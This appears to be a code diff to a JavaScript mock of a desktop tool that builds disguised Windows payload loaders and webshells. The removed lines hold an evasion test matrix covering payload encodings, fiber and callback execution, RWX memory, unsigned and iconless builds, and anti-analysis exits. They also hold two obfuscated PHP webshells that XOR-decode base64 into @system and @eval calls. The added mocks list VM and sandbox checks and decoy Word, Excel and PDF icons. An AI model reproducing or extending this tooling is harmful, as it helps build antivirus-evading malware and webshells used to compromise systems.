@@ -23,68 +23,6 @@
 
   const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-  const MATRIX = [
-    ["base", "基线: 完全按当前配置"],
-    ["enc_uuid", "仅改: 编码=uuid"],
-    ["enc_b64", "仅改: 编码=b64"],
-    ["enc_b32", "仅改: 编码=b32"],
-    ["enc_chunk_r", "仅改: 编码=chunk_r(块随机倒序)"],
-    ["enc_raw", "仅改: 编码=raw(明文数组)"],
-    ["no_obf", "仅改: 关掉代码随机化"],
-    ["mode_fiber", "仅改: 执行方式=fiber"],
-    ["mode_callback", "仅改: 执行方式=callback"],
-    ["prot_rwx", "仅改: 内存属性=RWX"],
-    ["prot_auto", "仅改: 内存属性=auto"],
-    ["no_res", "仅改: 去掉版本信息/清单"],
-    ["no_icon", "仅改: 不挂图标"],
-    ["no_sign", "仅改: 不自签名"],
-    ["anti_strict", "仅改: 反分析遇可疑环境退出"],
-    ["console", "仅改: 控制台版(有黑框)"],
-  ];
-
-  const WS_SAMPLE = `<?php
-// qk3md9x1 wp2mska
-function tz8ma1($s, $k) {
-    $r = '';
-    for ($i = 0; $i < strlen($s); $i++) { $r .= chr(ord($s[$i]) ^ $k); }
-    return $r;
-}
-if (false) { $v9xqp = 'mm103kkd'; }
-$b1nre8sq = "UikkMycjMyUiLVEOUSs=";
-$fk28mz = tz8ma1(base64_decode($b1nre8sq), 0x7A);
-@system($fk28mz);`;
-
-  const INSPECT = {
-    ok: true,
-    path: "/tmp/loader.exe",
-    size: 220688,
-    sha256: "c1cbcb977c21bed3a1f0e4d9b8c7a6f5e4d3c2b1a0f9e8d7c6b5a4938271605",
-    machine: "x86-64",
-    bits: 64,
-    timestamp: "2025-02-03 01:19:37 UTC",
-    signed: true,
-    has_resources: true,
-    score: 90,
-    findings: [
-      { id: "arch", title: "目标架构", level: "pass", detail: "x86-64 (64-bit)", hint: "" },
-      { id: "entropy", title: "节表熵值", level: "pass", detail: "无高熵节（最高 6.22）", hint: "" },
-      { id: "rwx", title: "RWX 节", level: "pass", detail: "没有同时可写可执行的节", hint: "" },
-      { id: "sections", title: "节表结构", level: "pass", detail: "10 个节，虚拟总大小 0.20 MB", hint: "" },
-      { id: "res", title: "资源伪装", level: "pass", detail: "存在 .rsrc（图标/版本信息已挂载）", hint: "" },
-      { id: "sign", title: "Authenticode 签名", level: "pass", detail: "有证书表 (214016 bytes)", hint: "" },
-      { id: "ts", title: "PE 时间戳", level: "pass", detail: "2025-02-03 01:19:37 UTC", hint: "" },
-      { id: "size", title: "产物体积", level: "pass", detail: "0.21 MB", hint: "" },
-      {
-        id: "imports",
-        title: "可疑注入相关字符串",
-        level: "warn",
-        detail: "明文出现: VirtualAlloc, VirtualProtect",
-        hint: "这些字符串留在二进制里会被静态规则直接匹配。",
-      },
-      { id: "blobs", title: "长串载荷痕迹", level: "pass", detail: "未发现超长连续编码串", hint: "" },
-    ],
-  };
-
   window.__TAURI__ = {
     event: {
       listen: async (name, cb) => {
@@ -99,9 +37,17 @@ $fk28mz = tz8ma1(base64_decode($b1nre8sq), 0x7A);
           case "check_env":
             return fake;
           case "app_version":
-            return "1.2.0";
+            return "1.4.1";
           case "has_brew":
             return true;
+          case "host_info":
+            return {
+              os: "macOS",
+              can_install: true,
+              pkg_manager: "brew",
+              install_hint: "brew install mingw-w64 osslsigncode",
+            };
+
           case "install_deps": {
             const pkgs = a.pkgs || [];
             const total = pkgs.length;
@@ -125,6 +71,28 @@ $fk28mz = tz8ma1(base64_decode($b1nre8sq), 0x7A);
             emit("dep-install", { phase: "done", pkg: "", line: "", step: total, total });
             return null;
           }
+          case "config_load":
+            return {
+              config: {
+                schema_version: 1,
+                general: { log_level: "info", trace: true, trace_dir: "" },
+                build: { default_arch: "x64", default_encoding: "chunk", default_protect: "rx", out_dir: "" },
+                tools: { compiler_x64: "", compiler_x86: "", windres: "", osslsigncode: "", openssl: "", min_osslsigncode: "2.0.0" },
+                envcheck: { enabled: true, strict: false, rules_path: "", lab: { expect_no_hypervisor: true, min_ram_mb: 8192, min_cpu: 4, min_disk_gb: 5, require_tools: ["compiler_x64", "windres"] }, files: [] },
+                extra: {},
+              },
+              notes: [{ level: "info", msg: "配置已从 schema v0 迁移到 v1" }],
+              path: "/Users/sys0ne/.macloader/config.toml",
+            };
+          case "config_save":
+            return a.cfg ? "/Users/sys0ne/.macloader/config.toml" : "";
+          case "config_reset":
+            return "/Users/sys0ne/.macloader/backups/config-1760400000.toml";
+          case "modules_list":
+            return [
+              { id: "build.exe", name: "PE 构建", kind: "build", cli: "--payload", capabilities: ["encode", "resource", "sign"], added_in: "1.4.1" },
+              { id: "envcheck.host", name: "宿主环境检测", kind: "diagnose", cli: "--env-check", capabilities: ["vm", "sandbox", "files", "lab"], added_in: "1.5.0" },
+            ];
           case "list_icons":
             return ["word", "excel", "ppt", "pdf", "pdf-2", "pdf-3", "notepad"];
           case "list_dir":
@@ -162,113 +130,6 @@ $fk28mz = tz8ma1(base64_decode($b1nre8sq), 0x7A);
               payload_file: "",
               sha256: "c1cbcb977c21bed3a1f0e4d9b8c7a6f5e4d3c2b1a0f9e8d7c6b5a4938271605",
               payload_sha256: "a1b2c3d4e5f60718293a4b5c6d7e8f90112233445566778899aabbccddeeff00",
-            };
-          case "run_matrix": {
-            const rows = [];
-            for (let i = 0; i < MATRIX.length; i++) {
-              const [suffix, desc] = MATRIX[i];
-              await sleep(120);
-              const row = {
-                suffix,
-                desc,
-                ok: suffix !== "enc_raw",
-                size: suffix === "no_icon" ? 51200 : 240000 + Math.floor(Math.random() * 3000),
-                sha256: (suffix + "0000000000000000000000000000000000").slice(0, 64),
-                output: suffix === "enc_raw" ? "" : `/tmp/mx/${suffix}.exe`,
-                error: suffix === "enc_raw" ? "编译失败: payload 含未转义字符" : "",
-              };
-              rows.push(row);
-              emit("matrix-progress", {
-                phase: "row",
-                step: i + 1,
-                total: MATRIX.length,
-                row,
-              });
-            }
-            emit("matrix-progress", {
-              phase: "done",
-              step: MATRIX.length,
-              total: MATRIX.length,
-              row: null,
-            });
-            return rows;
-          }
-          case "ws_generate": {
-            await sleep(300);
-            return {
-              ok: true,
-              log:
-                "[1] 命令执行型（明文为取参表达式）\n" +
-                "[2] 编码链: XOR 0x7A → Base64\n" +
-                "[3] 变换: 变量随机化=开 垃圾代码=开 字符串拆分=开\n" +
-                "[4] OK -> /tmp/shell.php (352 bytes)",
-              output: "/tmp/shell.php",
-              size: WS_SAMPLE.length,
-              code: WS_SAMPLE,
-              key: 0x7a,
-            };
-          }
-          case "ws_matrix": {
-            const V = [
-              ["base", "基线: 全部变换开启"],
-              ["no_rename", "仅改: 关掉变量名随机化"],
-              ["no_junk", "仅改: 关掉垃圾代码"],
-              ["no_split", "仅改: 关掉字符串拆分"],
-              ["enc_xor_only", "仅改: 只用 XOR"],
-              ["enc_b64_only", "仅改: 只用 Base64"],
-              ["enc_rev", "仅改: XOR + 字节逆序"],
-              ["enc_chunk", "仅改: XOR + 分块插桩"],
-              ["enc_none", "仅改: 不编码(明文)"],
-              ["plain", "仅改: 关掉全部变换"],
-            ];
-            return V.map(([suffix, desc]) => ({
-              suffix,
-              desc,
-              ok: true,
-              size: 400 + Math.floor(Math.random() * 400),
-              sha256: (suffix + "0".repeat(64)).slice(0, 64),
-              output: `/tmp/wsmx/wsmx_${suffix}.php`,
-              error: "",
-            }));
-          }
-          case "ws_wrap": {
-            await sleep(280);
-            const lang = a.opts && a.opts.lang ? a.opts.lang : "php";
-            const sample =
-              lang === "php"
-                ? '<?php\n// jx3md9 kp2mka\nfunction tz8ma1($s, $k) {\n    $r = "";\n    for ($i = 0; $i < strlen($s); $i++) { $r .= chr(ord($s[$i]) ^ $k); }\n    return $r;\n}\n$zzub = "BwRLU0sxXlhTVBsZU1IZADEEBQ==";\n$csmf = tz8ma1(base64_decode($zzub), 0x3B);\n@eval("?>" . $csmf);\n'
-                : "<%\n' 混淆后的脚本\n%>";
-            return {
-              ok: true,
-              log:
-                "[1] 源脚本: /tmp/orig.php (147 bytes)\n" +
-                "[2] 模式: 整体编码 + eval（XOR 0x8C → Base64）\n" +
-                "[3] 变换: 变量随机化=开 垃圾代码=开 字符串拆分=开 剥离注释=开\n" +
-                "[4] OK -> /tmp/ob.php (147 -> 733 bytes)",
-              output: "/tmp/ob.php",
-              src_size: 147,
-              size: 733,
-              code: sample,
-              key: 0x8c,
-              mode: lang === "php" ? "整体编码 + eval" : "字符串变换",
-            };
-          }
-          case "inspect_exe":
-            await sleep(220);
-            return INSPECT;
-          case "verify_exe":
-            await sleep(200);
-            return {
-              ok: true,
-              backend: a.backend || "wine",
-              ran: true,
-              marker: true,
-              exit_code: 0,
-              elapsed_ms: 180,
-              stdout: "VERIFY_OK ready",
-              stderr: "",
-              error: "",
-              marker_path: "/tmp/macloader_verify.marker",
             };
           case "experiments_list":
             return [
